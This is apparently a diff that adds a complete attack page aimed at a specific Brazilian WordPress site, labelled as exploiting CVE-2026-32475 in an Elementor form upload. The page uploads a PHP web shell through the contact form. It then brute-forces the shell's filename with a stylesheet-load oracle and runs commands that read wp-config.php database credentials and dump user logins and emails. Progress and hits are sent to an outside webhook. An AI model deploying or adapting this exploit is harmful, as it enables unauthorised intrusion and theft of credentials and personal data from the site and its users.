@@ -1,0 +1,119 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>RVG sweep — CVE-2026-32475</title>
+<style>
+body{font:16px/1.45 system-ui,sans-serif;margin:12px;background:#101418;color:#e8ecef}
+h3{margin:4px 0 10px}
+#st{font-weight:700;color:#8fd}
+#pb{height:10px;background:#2a3138;border-radius:5px;overflow:hidden;margin:8px 0}
+#pbi{height:100%;width:0%;background:#3fb87d;transition:width .3s}
+#log{font:12px/1.5 ui-monospace,monospace;color:#9ab;margin:6px 0;max-height:16vh;overflow:auto}
+iframe{width:100%;height:42vh;border:1px solid #3a4148;background:#fff;border-radius:6px}
+button{font-size:15px;padding:9px 13px;margin:4px 4px 4px 0;border-radius:8px;border:0;background:#2c3640;color:#e8ecef}
+button.go{background:#2e7d5b}
+#bat button{background:#3a2c40}
+small{color:#8b98a5}
+</style>
+</head>
+<body>
+<h3>RVG sweep <small>— lane celular · CVE-2026-32475</small></h3>
+<div id="st">toque em “Iniciar varredura”</div>
+<div id="pb"><div id="pbi"></div></div>
+<div id="log"></div>
+<iframe id="fr" title="alvo"></iframe>
+<div id="ctl">
+<button class="go" id="go">▶ Iniciar varredura</button>
+<button id="up">⬆ Nova upload (40 partes)</button>
+<button id="stop">⏸ Pausar</button>
+</div>
+<div id="bat" hidden><b>Bateria (toca e lê no iframe):</b><br><span id="batbtns"></span></div>
+<small>oracle: &lt;link&gt; onload=existe(200) · onerror=404 · cada 200 vira preview + telemetria p/ PC</small>
+<script>
+const WH="https://webhook.site/f8908dc3-219f-4545-bb40-9ef0285c80ad";
+const ORIGIN="https://rotaverdegoias.com.br/wp-content/uploads/elementor/forms/";
+const $=id=>document.getElementById(id);
+function beacon(o){o.ts=Date.now();try{fetch(WH,{method:"POST",mode:"no-cors",headers:{"Content-Type":"text/plain"},body:JSON.stringify(o)}).catch(()=>{});}catch(e){}}
+function log(s){const d=document.createElement("div");d.textContent=s;$("log").prepend(d);}
+let running=false,stopF=false,hitName=null,cands=[],seenTrue={},phaseDrawn={};
+const PHASES=[[0x6b17beec,"m4·61"],[0x6b181bf0,"mg2a·40"],[0x6b181c03,"mg2b·40"],[0x6b17beef,"m5·1"],[0x6b17beeb,"v-1"],[0x6b17beed,"v+1"]];
+const CAP=40000,W=24;
+const FINDW='W=$(find ~ /home -maxdepth 5 -name wp-config.php 2>/dev/null | head -1);';
+const CREDS=FINDW+'H=$(grep DB_HOST $W|cut -d"\'" -f4);U=$(grep DB_USER $W|cut -d"\'" -f4);P=$(grep DB_PASSWORD $W|cut -d"\'" -f4);D=$(grep DB_NAME $W|cut -d"\'" -f4);';
+const BATS=[
+["b1 env","id; pwd; php -v | head -2; which mysql wp curl tar gzip"],
+["b2 config",FINDW+'echo ROOT=$W; grep -E "DB_NAME|DB_USER|DB_PASSWORD|DB_HOST|table_prefix" $W'],
+["b3 tabelas",CREDS+'mysql -h$H -u$U -p$P $D -e "SHOW TABLES; SELECT table_name,table_rows FROM information_schema.tables WHERE table_schema=\'$D\';"'],
+["b4 users+caps",CREDS+'T=$(grep table_prefix $W|sed "s/.*\'\\([^\']*\\)\'.*/\\1/"); mysql -h$H -u$U -p$P $D -e "SELECT ID,user_login,user_email,user_registered FROM ${T}users; SELECT um.user_id,u.user_login,um.meta_value FROM ${T}usermeta um JOIN ${T}users u ON u.ID=um.user_id WHERE um.meta_key LIKE \'%capabilities%\';"']
+];
+function probe(nm){return new Promise(res=>{const l=document.createElement("link");l.rel="stylesheet";let done=false;
+const fin=ok=>{if(done)return;done=true;l.onload=l.onerror=null;setTimeout(()=>{try{l.remove()}catch(e){}},0);res(ok);};
+l.onload=()=>fin(true);l.onerror=()=>fin(false);
+l.href=ORIGIN+nm+".php/?z="+Math.random().toString(36).slice(2);
+document.head.appendChild(l);setTimeout(()=>fin(false),15000);});}
+async function run(){
+if(running)return;running=true;stopF=false;
+beacon({ev:"start",ua:navigator.userAgent.slice(0,90)});
+for(let pi=0;pi<PHASES.length&&!stopF;pi++){
+const sec=PHASES[pi][0],label=PHASES[pi][1],hex=sec.toString(16);
+let drawn=phaseDrawn[pi]||0;const tStart=Date.now();
+beacon({ev:"phase",i:pi,sec:hex,label,d0:drawn});
+while(drawn<CAP&&!stopF){
+const names=[],ps=[];
+for(let i=0;i<W;i++){const u=((Math.random()*1048576)|0).toString(16).padStart(5,"0");const nm=hex+u;names.push(nm);ps.push(probe(nm));}
+const rs=await Promise.all(ps);drawn+=rs.length;phaseDrawn[pi]=drawn;
+try{localStorage.setItem("rvsw",JSON.stringify({phaseDrawn,hitName,cands}));}catch(e){}
+$("pbi").style.width=Math.min(100,(pi*CAP+Math.min(drawn,CAP))/(CAP*PHASES.length)*100)+"%";
+$("st").textContent=label+" — "+drawn.toLocaleString()+" probes (fase "+(pi+1)+"/"+PHASES.length+")";
+for(let i=0;i<rs.length;i++){
+if(rs[i]&&!seenTrue[names[i]]){seenTrue[names[i]]=1;cands.push(names[i]);hitName=names[i];
+$("fr").src=ORIGIN+names[i]+".php/";
+log("200! "+names[i]);beacon({ev:"cand",name:names[i],i:pi,d:drawn});
+$("bat").hidden=false;}
+}
+if((drawn%4800)<W)beacon({ev:"prog",i:pi,d:drawn,ms:Date.now()-tStart});
+await new Promise(r=>setTimeout(r,40));
+}
+if(!stopF&&drawn>=CAP){log("fase "+label+" esgotada sem hit novo");beacon({ev:"phEOF",i:pi,d:drawn});}
+}
+if(!stopF){$("st").textContent="todas as fases esgotadas";beacon({ev:"allEOF",n:cands.length});}
+running=false;
+}
+$("go").onclick=run;
+$("stop").onclick=()=>{stopF=true;running=false;$("st").textContent="pausado (hit="+(hitName||"-")+" cands="+cands.length+")";beacon({ev:"stop",n:cands.length});};
+$("up").onclick=async()=>{
+const t0=Math.floor(Date.now()/1000);beacon({ev:"up0",sec:t0.toString(16)});
+const PAY='<?php header("Content-Type: text/plain");echo "RVG-PHONE\\n";echo "dir=".__DIR__."\\n";$fs=@scandir(__DIR__)?:[];echo "n=".count($fs)."\\n";foreach($fs as $f){if(substr($f,0,1)!==".")echo " ".$f."\\n";}if(isset($_GET["c"])){echo "SHELL:".((string)@shell_exec($_GET["c"]." 2>&1"))."\\n";}?>';
+const fd=new FormData();
+fd.append("action","elementor_pro_forms_send_form");fd.append("post_id","47");fd.append("form_id","29ea748");fd.append("queried_id","47");
+fd.append("referer_title","Contato - Rota Verde Goias");
+fd.append("form_fields[name]","Lane Celular");fd.append("form_fields[email]","poc-phone@example.com.br");
+fd.append("form_fields[message]","PoC lane celular.");fd.append("form_fields[assunto_ouvidoria]","Elogio");
+fd.append("form_fields[tipo_pessoa]","Pessoa fisica");fd.append("form_fields[field_1c798fe]","12.345.678/0001-90");
+fd.append("form_fields[field_9860879]","12.345.678/0001-90");fd.append("form_fields[field_15bd7d3]","(62)99999-9999");
+fd.append("form_fields[field_57eeea8][]",new File([""],""));
+for(let k=0;k<40;k++)fd.append("form_fields[field_57eeea8][]",new File([PAY],"phone.php ",{type:"application/x-php"}));
+const ifr=document.createElement("iframe");ifr.style.display="none";ifr.name="upfrm";document.body.appendChild(ifr);
+const f=document.createElement("form");f.method="post";f.action="https://rotaverdegoias.com.br/wp-admin/admin-ajax.php";
+f.target="upfrm";f.enctype="multipart/form-data";f.style.display="none";
+for(const pair of fd.entries()){const key=pair[0],v=pair[1];const i=document.createElement("input");
+if(v instanceof File){const dt=new DataTransfer();dt.items.add(v);i.type="file";i.files=dt.files;}
+else{i.type="hidden";i.value=v;}
+i.name=key;f.appendChild(i);}
+document.body.appendChild(f);f.submit();
+await new Promise(r=>setTimeout(r,12000));
+beacon({ev:"upDone",sec0:t0.toString(16),sec1:(t0+12).toString(16)});
+try{f.remove();ifr.remove();}catch(e){}
+PHASES.unshift([t0,"phoneA"],[t0+2,"phoneB"]);
+log("upload enviada — fases phoneA/B added ("+t0.toString(16)+".."+(t0+12).toString(16)+") — pare e reinicie p/ varrer");
+};
+BATS.forEach(b=>{const el=document.createElement("button");el.textContent=b[0];
+el.onclick=()=>{if(!hitName)return;$("fr").src=ORIGIN+hitName+".php/?c="+encodeURIComponent(b[1]);beacon({ev:"bat",cmd:b[0]});};
+$("batbtns").appendChild(el);});
+window.addEventListener("load",()=>{beacon({ev:"pageview"});
+try{const s=JSON.parse(localStorage.getItem("rvsw")||"null");if(s){phaseDrawn=s.phaseDrawn||{};cands=s.cands||[];seenTrue={};cands.forEach(c=>seenTrue[c]=1);hitName=cands[0]||null;if(cands.length){$("bat").hidden=false;$("fr").src=ORIGIN+cands[0]+".php/";log("retomado: "+cands.length+" candidato(s)");}}}catch(e){}});
+</script>
+</body>
+</html>
